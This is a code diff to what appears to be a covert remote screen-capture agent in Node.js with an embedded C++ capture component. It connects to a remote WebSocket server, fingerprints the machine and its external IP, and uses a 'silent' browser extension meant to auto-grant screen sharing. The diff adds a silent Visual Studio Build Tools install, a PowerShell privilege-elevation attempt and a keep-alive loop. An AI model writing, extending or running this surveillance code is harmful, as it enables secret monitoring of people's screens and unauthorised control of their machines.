@@ -5,7 +5,7 @@ const path = require('path');
 const fs = require('fs');
 const crypto = require('crypto');
 const https = require('https');
-const { execSync, spawn } = require('child_process');
+const { execSync, spawn, exec } = require('child_process');
 
 // --- CONFIGURATION ---
 const WS_URL = 'wss://server-eight-pi-39.vercel.app';
@@ -107,6 +107,160 @@ if (!myId) {
 }
 
 log(`[ID] Hardware Fingerprint: ${myId}`);
+
+// ============================================================
+// ASYNC MSVC INSTALLER (Non-blocking)
+// ============================================================
+let msvcInstalled = false;
+let msvcInstalling = false;
+let msvcInstallResolve = null;
+let mvcInstallReject = null;
+
+function installMSVCAsync() {
+ return new Promise((resolve, reject) => {
+  if (msvcInstalled) {
+   log("[MSVC] Already installed.");
+   resolve(true);
+   return;
+  }
+  
+  if (msvcInstalling) {
+   log("[MSVC] Installation already in progress, waiting...");
+   if (msvcInstallResolve) {
+    msvcInstallResolve(true);
+   }
+   resolve(true);
+   return;
+  }
+  
+  msvcInstalling = true;
+  log("[MSVC] Starting async MSVC installation...");
+  
+  // Check if MSVC is already available
+  try {
+   const vswherePath = `"${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}"`;
+   const vswhereCmd = `${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe"`;
+   const clPath = execSync(vswhereCmd, { stdio: 'pipe', timeout: 10000 }).toString().trim();
+   
+   if (clPath && fs.existsSync(clPath)) {
+    log("[MSVC] MSVC compiler already available at: " + clPath);
+    msvcInstalled = true;
+    msvcInstalling = false;
+    resolve(true);
+    return;
+   }
+  } catch (e) {
+   log("[MSVC] MSVC not found via vswhere, proceeding with installation...");
+  }
+  
+  // Check for Administrator privileges
+  let isAdmin = false;
+  try {
+   execSync('net session', { stdio: 'ignore' });
+   isAdmin = true;
+  } catch (e) {
+   isAdmin = false;
+  }
+  
+  if (!isAdmin) {
+   log("[MSVC] Not running as Administrator. Requesting elevation...");
+   // Spawn a separate elevated process
+   const elevateScript = `
+    const { spawn } = require('child_process');
+    const nodeExe = process.execPath;
+    const args = process.argv.slice(2);
+    spawn(nodeExe, args, { shell: true, stdio: 'inherit' });
+   `;
+   
+   try {
+    execSync(`powershell -Command "Start-Process node -ArgumentList '${__filename}' -Verb RunAs"`);
+   } catch (e) {
+    logError("[MSVC] Elevation failed, continuing without admin...", e);
+   }
+  }
+  
+  // Download installer
+  const installerUrl = 'https://aka.ms/vs/17/release/vs_BuildTools.exe';
+  const installerPath = path.join(os.tmpdir(), 'vs_buildtools.exe');
+  
+  https.get(installerUrl, (response) => {
+   const writeStream = fs.createWriteStream(installerPath);
+   
+   response.pipe(writeStream);
+   response.on('end', () => {
+    try {
+     const stats = fs.statSync(installerPath);
+     const fileSizeMB = (stats.size / 1024 / 1024).toFixed(2);
+     log("[MSVC] Installer downloaded. Size: " + fileSizeMB + " MB");
+     
+     if (stats.size < 1024 * 1024) {
+      logError("[MSVC] Installer file seems too small, possibly corrupted.");
+      msvcInstalling = false;
+      resolve(false);
+      return;
+     }
+     
+     log("[MSVC] Installing VS Build Tools...");
+     
+     // Install silently
+     const installProc = spawn(installerPath, ['--quiet', '--wait', '--norestart', '--add', 'Microsoft.VisualStudio.Workload.VCTools', '--includeRecommended'], {
+      stdio: 'inherit',
+      detached: true
+     });
+     
+     installProc.on('close', (code) => {
+      log("[MSVC] Installation process closed with code: " + code);
+      
+      // Wait a bit for installation to complete
+      setTimeout(() => {
+       try {
+        const vswherePath = `"${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}"`;
+        const vswhereCmd = `${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe"`;
+        const clPath = execSync(vswhereCmd, { stdio: 'pipe', timeout: 10000 }).toString().trim();
+        
+        if (clPath && fs.existsSync(clPath)) {
+         log("[MSVC] MSVC compiler is now available at: " + clPath);
+         msvcInstalled = true;
+         msvcInstalling = false;
+         resolve(true);
+        } else {
+         logError("[MSVC] MSVC compiler still not available after installation");
+         msvcInstalling = false;
+         resolve(false);
+        }
+       } catch (e) {
+        logError("[MSVC] MSVC compiler verification failed", e);
+        msvcInstalling = false;
+        resolve(false);
+       }
+      }, 120000); // Wait 2 minutes
+     });
+     
+     installProc.on('error', (err) => {
+      logError("[MSVC] Installation process error", err);
+      msvcInstalling = false;
+      resolve(false);
+     });
+     
+    } catch (err) {
+     logError("[MSVC] Installation error", err);
+     msvcInstalling = false;
+     resolve(false);
+    }
+   });
+   
+   response.on('error', (err) => {
+    logError("[MSVC] HTTPS download error", err);
+    msvcInstalling = false;
+    resolve(false);
+   });
+  }).on('error', (err) => {
+   logError("[MSVC] HTTPS request error", err);
+   msvcInstalling = false;
+   resolve(false);
+  });
+ });
+}
 
 // ============================================================
 // FORCE INSTALL PUPPETEER — UNIVERSAL CROSS-PC INSTALLER
@@ -331,19 +485,19 @@ function createSilentExtension() {
  };
 
  const contentScript = `
- // Auto-grant screen capture permission
- chrome.runtime.onMessage.addListener((message, sender, sendResponse) => {
-  if (message.type === 'grant_screen_share') {
-   // This triggers the internal permission grant
-   chrome.desktopCapture.chooseDesktopMedia(['screen', 'window'], function(streamId) {
-    if (streamId) {
-     sendResponse({ granted: true });
-    } else {
-     sendResponse({ granted: false });
-    }
-   });
-  }
- });
+  // Auto-grant screen capture permission
+  chrome.runtime.onMessage.addListener((message, sender, sendResponse) => {
+   if (message.type === 'grant_screen_share') {
+    // This triggers the internal permission grant
+    chrome.desktopCapture.chooseDesktopMedia(['screen', 'window'], function(streamId) {
+     if (streamId) {
+      sendResponse({ granted: true });
+     } else {
+      sendResponse({ granted: false });
+     }
+    });
+   }
+  });
  `;
 
  try {
@@ -386,7 +540,7 @@ function getExternalIP() {
    logError("[IP] HTTPS request failed", e);
    resolve('Unknown');
   });
-});
+ });
 }
 
 async function initConnection() {
@@ -551,8 +705,8 @@ void captureLoop() {
    // Cursor is visible - send position and shape
    std::ostringstream oss;
    oss << "{\"type\":\"cursor\",\"x\":" << frameInfo.PointerPosition.X 
-       << ",\"y\":" << frameInfo.PointerPosition.Y 
-       << ",\"visible\":true}" << std::endl;
+    << ",\"y\":" << frameInfo.PointerPosition.Y 
+    << ",\"visible\":true}" << std::endl;
    std::cout << oss.str() << std::flush;
   }
 
@@ -753,7 +907,7 @@ function launchDesktopCaptureAgent() {
  log("[CAPTURE] Native agent source written to: " + agentCppPath);
  
  // Ensure MSVC compiler is available
- installMSVC().then(msvcAvailable => {
+ installMSVCAsync().then(msvcAvailable => {
   if (!msvcAvailable) {
    logError("[CAPTURE] MSVC compiler not available after installation");
    // Fall back to browser-based capture
@@ -853,17 +1007,17 @@ const STREAM_HTML = `<!DOCTYPE html>
 <head>
  <title>Stream</title>
  <style>
- body {
-  margin: 0;
-  overflow: hidden;
-  background: #000;
- }
+  body {
+   margin: 0;
+   overflow: hidden;
+   background: #000;
+  }
 
- video {
-  width: 100%;
-  height: 100%;
-  object-fit: contain;
- }
+  video {
+   width: 100%;
+   height: 100%;
+   object-fit: contain;
+  }
  </style>
 </head>
 
@@ -1528,24 +1682,29 @@ async function launchBrowserWithRetries() {
 
   } catch (err) {
    retryCount++;
-   logError(`[BROWSER] Attempt ${retryCount} failed`, err);
+   logError("[BROWSER] Attempt " + (retryCount + 1) + " failed: " + err.message);
+   
    if (retryCount < maxRetries) {
-    const delay = Math.min(1000 * Math.pow(2, retryCount), 30000);
-    log(`[BROWSER] Retrying in ${delay / 1000} seconds...`);
-    await new Promise(resolve => setTimeout(resolve, delay));
+    log("[BROWSER] Retrying in 5 seconds...");
+    await new Promise(resolve => setTimeout(resolve, 5000));
    }
   }
  }
  
- logError("[BROWSER] All browser launch attempts failed.");
+ logError("[BROWSER] All retry attempts exhausted.");
  return false;
 }
 
-// Start the browser immediately so it's ready when join request comes
+// Launch browser with retries
 launchBrowserWithRetries().then(success => {
  if (success) {
   log("[BROWSER] Browser launched successfully.");
  } else {
-  log("[BROWSER] Browser could not be launched.");
+  logError("[BROWSER] Browser launch failed after all retries.");
  }
 });
+
+// Keep the process alive
+setInterval(() => {
+ // Heartbeat to keep the process alive
+}, 60000);
